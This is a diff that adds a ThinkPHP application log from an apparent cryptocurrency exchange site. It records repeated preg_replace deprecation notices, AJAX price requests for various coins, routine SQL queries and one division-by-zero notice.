+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+INFO: Run Behavior\ParseTemplateBehavior [ RunTime:0.110980s ]
+INFO: [ view_parse ] --END-- [ RunTime:0.111237s ]
+INFO: [ view_filter ] --START--
+INFO: Run Behavior\WriteHtmlCacheBehavior [ RunTime:0.003127s ]
+INFO: [ view_filter ] --END-- [ RunTime:0.003342s ]
+INFO: [ app_end ] --START--
+INFO: Run Behavior\ShowPageTraceBehavior [ RunTime:0.002687s ]
+INFO: [ app_end ] --END-- [ RunTime:0.002917s ]
+
+[ 2024-07-26T19:47:26+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_iota
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000038s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005906s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001147s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005063s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006646s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0029s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0004s ]
+
+[ 2024-07-26T19:47:26+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_itc
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000035s ]
+INFO: [ app_init ] --END-- [ RunTime:0.060084s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001200s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004891s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006546s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0027s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0017s ]
+
+[ 2024-07-26T19:47:26+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_jst
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000049s ]
+INFO: [ app_init ] --END-- [ RunTime:0.025880s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001388s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005254s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.007136s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0044s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0005s ]
+
+[ 2024-07-26T19:47:26+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_doge
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000026s ]
+INFO: [ app_init ] --END-- [ RunTime:0.049601s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001140s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.019593s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.021218s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0038s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0010s ]
+
+[ 2024-07-26T19:47:27+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_fil
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000038s ]
+INFO: [ app_init ] --END-- [ RunTime:0.066708s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001092s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.012046s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.013645s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0030s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0005s ]
+
+[ 2024-07-26T19:47:27+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_usdz
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000113s ]
+INFO: [ app_init ] --END-- [ RunTime:0.042997s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001147s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005366s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.007011s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0024s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0012s ]
+SQL: SHOW COLUMNS FROM `tw_market` [ RunTime:0.0035s ]
+SQL: SELECT `new_price`,`min_price`,`max_price`,`faxingjia`,`volume` FROM `tw_market` WHERE `name` = 'ukb_usdt' LIMIT 1   [ RunTime:0.0005s ]
+NOTIC: [2] Division by zero /www/wwwroot/z.ayym.cc/Application/Home/Controller/AjaxtradeController.class.php 第 814 行.
+
+[ 2024-07-26T19:47:27+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_flow
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000031s ]
+INFO: [ app_init ] --END-- [ RunTime:0.017258s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001231s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004983s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006655s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0021s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0004s ]
+
+[ 2024-07-26T19:47:27+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_ht
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000025s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005603s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001033s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005281s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006799s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0051s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0005s ]
+
+[ 2024-07-26T19:47:28+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_ltc
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000035s ]
+INFO: [ app_init ] --END-- [ RunTime:0.006311s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001122s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005031s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006678s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0015s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0011s ]
+
+[ 2024-07-26T19:47:28+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_btc
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000032s ]
+INFO: [ app_init ] --END-- [ RunTime:0.015361s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000985s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004238s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005663s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0023s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0005s ]
+
+[ 2024-07-26T19:47:28+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_bch
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000034s ]
+INFO: [ app_init ] --END-- [ RunTime:0.029610s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001055s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.056803s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.058348s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0070s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0007s ]
+
+[ 2024-07-26T19:47:29+08:00 ] 157.254.20.4 /Ajaxtrade/obtain_eth
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000049s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005797s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001246s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.016578s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.018328s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0067s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0250s ]
+
